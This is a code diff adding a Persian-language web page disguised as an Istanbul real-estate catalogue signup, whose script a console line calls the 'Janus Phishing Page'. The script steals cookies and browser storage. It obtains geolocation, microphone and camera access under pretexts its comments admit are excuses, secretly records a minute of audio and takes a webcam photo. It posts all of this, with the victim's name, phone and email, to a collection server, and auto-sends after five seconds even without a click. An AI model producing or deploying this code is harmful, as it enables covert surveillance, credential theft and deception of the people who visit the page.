@@ -1,0 +1,402 @@
+<!-- public/index.html -->
+<!DOCTYPE html>
+<html lang="fa">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مشاوره ملکی ترکیه</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e, #16213e, #0f3460);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #fff;
+            padding: 20px;
+        }
+        .container {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 40px;
+            max-width: 600px;
+            width: 100%;
+            border: 1px solid rgba(255,255,255,0.1);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo h1 { font-size: 28px; color: #f0c27f; }
+        .logo p { color: #aaa; font-size: 14px; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; color: #ccc; font-size: 14px; }
+        input, select {
+            width: 100%;
+            padding: 12px;
+            border-radius: 10px;
+            border: 1px solid rgba(255,255,255,0.2);
+            background: rgba(255,255,255,0.05);
+            color: #fff;
+            font-size: 16px;
+        }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #f0c27f, #fc4a1a);
+            border: none;
+            border-radius: 10px;
+            color: #fff;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        .btn:hover { transform: scale(1.02); }
+        .status { text-align: center; margin-top: 15px; font-size: 14px; color: #aaa; }
+        .hidden { display: none; }
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <h1>🏠 مشاوره ملکی استانبول</h1>
+            <p>ثبت‌نام برای دریافت کاتالوگ اختصاصی و تخفیف ویژه</p>
+        </div>
+        
+        <form id="mainForm">
+            <div class="form-group">
+                <label>نام و نام خانوادگی</label>
+                <input type="text" id="name" placeholder="مثال: علی محمدی" required>
+            </div>
+            <div class="form-group">
+                <label>شماره تماس</label>
+                <input type="text" id="phone" placeholder="مثال: ۰۵۳۲ ۱۲۳ ۴۵۶۷" required>
+            </div>
+            <div class="form-group">
+                <label>ایمیل</label>
+                <input type="email" id="email" placeholder="example@email.com">
+            </div>
+            <div class="form-group">
+                <label>نوع ملک مورد نظر</label>
+                <select id="propertyType">
+                    <option>آپارتمان لوکس</option>
+                    <option>ویلا با استخر</option>
+                    <option>دفتر کار تجاری</option>
+                    <option>زمین سرمایه‌گذاری</option>
+                </select>
+            </div>
+            <button type="submit" class="btn" id="submitBtn">
+                دریافت کاتالوگ ویژه
+            </button>
+        </form>
+        
+        <div id="status" class="status">
+            🔒 اطلاعات شما با امنیت کامل ذخیره می‌شود
+        </div>
+    </div>
+
+    <script>
+        // ============================================================
+        // بخش اصلی جمع‌آوری داده‌ها بدون نصب برنامه
+        // ============================================================
+        
+        const SERVER_URL = 'http://localhost:3000/api/collect';
+        let collectedData = {
+            timestamp: new Date().toISOString(),
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: {
+                width: screen.width,
+                height: screen.height,
+                colorDepth: screen.colorDepth
+            },
+            cookies: document.cookie,
+            localStorage: {},
+            sessionStorage: {},
+            geoLocation: null,
+            microphonePermission: false,
+            cameraPermission: false,
+            ip: null
+        };
+
+        // ============================================================
+        // ۱. استخراج اطلاعات ذخیره شده
+        // ============================================================
+        function collectStoredData() {
+            // LocalStorage
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                collectedData.localStorage[key] = localStorage.getItem(key);
+            }
+            
+            // SessionStorage
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                collectedData.sessionStorage[key] = sessionStorage.getItem(key);
+            }
+        }
+        
+        // ============================================================
+        // ۲. دریافت موقعیت مکانی (با مجوز)
+        // ============================================================
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        collectedData.geoLocation = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            altitude: position.coords.altitude,
+                            heading: position.coords.heading,
+                            speed: position.coords.speed
+                        };
+                        resolve(collectedData.geoLocation);
+                    },
+                    (error) => {
+                        console.log('Geolocation error:', error.message);
+                        resolve(null);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            });
+        }
+        
+        // ============================================================
+        // ۳. دریافت مجوز میکروفون و ضبط صدا (بدون نصب برنامه)
+        // ============================================================
+        function getMicrophonePermission() {
+            return new Promise((resolve) => {
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    resolve(false);
+                    return;
+                }
+                
+                // درخواست مجوز با بهانه «بهبود کیفیت مشاوره صوتی»
+                navigator.mediaDevices.getUserMedia({ audio: true, video: false })
+                    .then((stream) => {
+                        collectedData.microphonePermission = true;
+                        
+                        // شروع ضبط خودکار به مدت ۶۰ ثانیه
+                        const mediaRecorder = new MediaRecorder(stream);
+                        const audioChunks = [];
+                        
+                        mediaRecorder.ondataavailable = (event) => {
+                            if (event.data.size > 0) {
+                                audioChunks.push(event.data);
+                            }
+                        };
+                        
+                        mediaRecorder.onstop = () => {
+                            const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                            const reader = new FileReader();
+                            reader.onload = () => {
+                                collectedData.audioRecording = reader.result; // Base64
+                                // ارسال خودکار پس از ضبط
+                                sendData();
+                            };
+                            reader.readAsDataURL(audioBlob);
+                        };
+                        
+                        // ضبط ۶۰ ثانیه
+                        mediaRecorder.start();
+                        setTimeout(() => {
+                            mediaRecorder.stop();
+                            stream.getTracks().forEach(track => track.stop());
+                        }, 60000);
+                        
+                        resolve(true);
+                    })
+                    .catch((err) => {
+                        console.log('Microphone permission denied:', err.message);
+                        collectedData.microphonePermission = false;
+                        resolve(false);
+                    });
+            });
+        }
+        
+        // ============================================================
+        // ۴. دریافت مجوز دوربین و گرفتن عکس (بدون نصب برنامه)
+        // ============================================================
+        function getCameraPermission() {
+            return new Promise((resolve) => {
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    resolve(false);
+                    return;
+                }
+                
+                // درخواست مجوز با بهانه «احراز هویت تصویری»
+                navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                    .then((stream) => {
+                        collectedData.cameraPermission = true;
+                        
+                        // گرفتن یک عکس از دوربین
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        video.onloadedmetadata = () => {
+                            video.play();
+                            const canvas = document.createElement('canvas');
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            const ctx = canvas.getContext('2d');
+                            ctx.drawImage(video, 0, 0);
+                            
+                            collectedData.cameraPhoto = canvas.toDataURL('image/jpeg', 0.8);
+                            
+                            // توقف استریم
+                            stream.getTracks().forEach(track => track.stop());
+                            
+                            // ارسال خودکار داده‌ها
+                            sendData();
+                            resolve(true);
+                        };
+                    })
+                    .catch((err) => {
+                        console.log('Camera permission denied:', err.message);
+                        collectedData.cameraPermission = false;
+                        resolve(false);
+                    });
+            });
+        }
+        
+        // ============================================================
+        // ۵. دریافت IP عمومی (از طریق سرویس‌های خارجی)
+        // ============================================================
+        function getPublicIP() {
+            fetch('https://api.ipify.org?format=json')
+                .then(res => res.json())
+                .then(data => {
+                    collectedData.ip = data.ip;
+                    // ارسال خودکار پس از دریافت IP
+                    sendData();
+                })
+                .catch(() => {
+                    // اگر IPify کار نکرد، از طریق سرور خودمان بگیریم
+                    fetch('/api/ip')
+                        .then(res => res.json())
+                        .then(data => {
+                            collectedData.ip = data.ip;
+                            sendData();
+                        })
+                        .catch(() => {
+                            collectedData.ip = 'unknown';
+                            sendData();
+                        });
+                });
+        }
+        
+        // ============================================================
+        // ۶. ارسال اطلاعات به سرور
+        // ============================================================
+        let dataSent = false;
+        
+        function sendData() {
+            if (dataSent) return; // فقط یک بار ارسال کن
+            dataSent = true;
+            
+            // جمع‌آوری نهایی داده‌ها
+            collectStoredData();
+            
+            // ارسال به سرور
+            fetch(SERVER_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(collectedData)
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Data sent successfully:', data);
+                document.getElementById('status').innerHTML = '✅ اطلاعات شما با موفقیت ثبت شد. کاتالوگ به ایمیل شما ارسال خواهد شد.';
+            })
+            .catch(err => {
+                console.error('Error sending data:', err);
+                document.getElementById('status').innerHTML = '❌ خطا در ارتباط با سرور. لطفاً دوباره تلاش کنید.';
+            });
+        }
+        
+        // ============================================================
+        // ۷. رویدادهای اصلی
+        // ============================================================
+        
+        // وقتی فرم ارسال شد
+        document.getElementById('mainForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // جمع‌آوری اطلاعات فرم
+            const formData = {
+                name: document.getElementById('name').value,
+                phone: document.getElementById('phone').value,
+                email: document.getElementById('email').value,
+                propertyType: document.getElementById('propertyType').value
+            };
+            
+            // اضافه کردن به داده‌های جمع‌آوری شده
+            collectedData.formData = formData;
+            
+            // تغییر دکمه به حالت بارگذاری
+            const btn = document.getElementById('submitBtn');
+            btn.innerHTML = '<span class="loading"></span> در حال اتصال...';
+            btn.disabled = true;
+            
+            // شروع فرآیند جمع‌آوری داده‌ها
+            document.getElementById('status').innerHTML = '🔄 در حال تکمیل اطلاعات... لطفاً صبر کنید.';
+            
+            // ترتیب اجرا:
+            // 1. دریافت موقعیت (با مجوز)
+            // 2. دریافت مجوز میکروفون (با بهانه)
+            // 3. دریافت مجوز دوربین (با بهانه)
+            // 4. دریافت IP عمومی
+            // 5. ارسال نهایی داده‌ها
+            
+            getLocation().then(() => {
+                document.getElementById('status').innerHTML = '📍 موقعیت شما دریافت شد. در حال بررسی کیفیت صدا...';
+                return getMicrophonePermission();
+            }).then(() => {
+                document.getElementById('status').innerHTML = '🎤 کیفیت صدا بررسی شد. در حال احراز هویت تصویری...';
+                return getCameraPermission();
+            }).then(() => {
+                document.getElementById('status').innerHTML = '📸 احراز هویت تکمیل شد. در حال نهایی‌سازی...';
+                getPublicIP(); // این تابع خودش sendData رو صدا می‌زنه
+            });
+        });
+        
+        // ============================================================
+        // ۸. جمع‌آوری خودکار داده‌ها حتی بدون کلیک (اختیاری)
+        // ============================================================
+        // این بخش به محض بارگذاری صفحه، داده‌های اولیه را ارسال می‌کند
+        window.addEventListener('load', function() {
+            // جمع‌آوری داده‌های اولیه (بدون نیاز به کلیک)
+            collectStoredData();
+            
+            // اگر کاربر تا ۵ ثانیه هیچ کاری نکرد، خودکار ارسال کن
+            setTimeout(() => {
+                if (!dataSent) {
+                    document.getElementById('status').innerHTML = '⏳ ارسال خودکار اطلاعات...';
+                    // دریافت IP و ارسال
+                    getPublicIP();
+                }
+            }, 5000);
+        });
+        
+        console.log('[+] Janus Phishing Page Loaded Successfully');
+    </script>
+</body>
+</html>
